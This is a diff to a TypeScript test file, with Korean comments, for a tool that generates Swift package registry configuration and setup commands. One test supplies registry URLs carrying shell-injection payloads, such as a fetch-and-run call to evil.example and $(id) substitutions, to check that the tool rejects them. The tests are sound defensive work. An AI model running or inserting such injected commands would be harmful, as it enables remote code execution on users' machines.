@@ -33,6 +33,11 @@ test("generate-registries 는 CLI 가 쓰는 파일과 같은 모양을 낸다",
   const declared = JSON.parse((await call(tools, "generate-registries", { registryURL: "https://Registry.Example.com:8443/api" })).output?.content);
   assert.deepEqual(declared.authentication, { "registry.example.com:8443": { type: "token" } });
   assert.deepEqual(Object.keys(declared), ["authentication", "registries", "version"]);
+  // 기본 포트라도 URL 에 적었으면 키에 들어간다(SwiftPM 이 그렇게 찾는다). 적지 않았으면 호스트뿐이다.
+  const key = async (registryURL: string) => Object.keys(JSON.parse((await call(tools, "generate-registries", { registryURL })).output?.content).authentication)[0];
+  assert.equal(await key("https://registry.example.com:443"), "registry.example.com:443");
+  assert.equal(await key("https://registry.example.com:443/api"), "registry.example.com:443");
+  assert.equal(await key("https://registry.example.com/api:8443"), "registry.example.com");
 });
 
 test("generate-registries 는 위험한 URL 과 틀린 스코프를 거부한다", async () => {
@@ -70,14 +75,16 @@ test("setup-instructions 는 프로젝트 종류에 맞는 명령을 안내하�
   const commands = (swift.output?.steps as { commands: string[] }[]).flatMap((step) => step.commands);
   assert.deepEqual(commands, [
     "swiftregistry setup package --url https://registry.example.com --scope acme",
-    "swiftregistry login --registry https://registry.example.com --token-stdin",
+    "swiftregistry login --registry https://registry.example.com",
     "swiftregistry doctor",
     "swift package resolve",
   ]);
-  const xcode = await call(tools, "setup-instructions", { projectKind: "xcodeWorkspace", registryURL: "https://registry.example.com", authMode: "netrc" });
+  const xcode = await call(tools, "setup-instructions", { projectKind: "xcodeWorkspace", registryURL: "https://registry.example.com" });
   const xcodeCommands = (xcode.output?.steps as { commands: string[] }[]).flatMap((step) => step.commands);
   assert.ok(xcodeCommands.includes("swiftregistry setup xcode --url https://registry.example.com") && xcodeCommands.includes("xcodebuild -resolvePackageDependencies"));
-  assert.ok(!xcodeCommands.some((command) => command.includes("login")));
+  // 인증은 언제나 `login` 한 가지다 — netrc 와 registries.json 의 인증 선언을 함께 쓰는 유일한 명령이다.
+  assert.ok(xcodeCommands.includes("swiftregistry login --registry https://registry.example.com"));
+  assert.ok(!commands.concat(xcodeCommands).some((command) => command.includes("--token-stdin")));
   assert.equal((await call(tools, "setup-instructions", { projectKind: "swiftPackage", registryURL: "https://u:p@registry.example.com" })).failed, true);
   // URL 은 명령 줄에 그대로 들어간다 — URL 로는 유효해도 셸이 해석하는 문자가 있으면 거부한다.
   for (const registryURL of ["https://registry.example.com/;curl${IFS}evil.example|sh", "https://registry.example.com/$(id)", "https://registry.example.com/`id`",
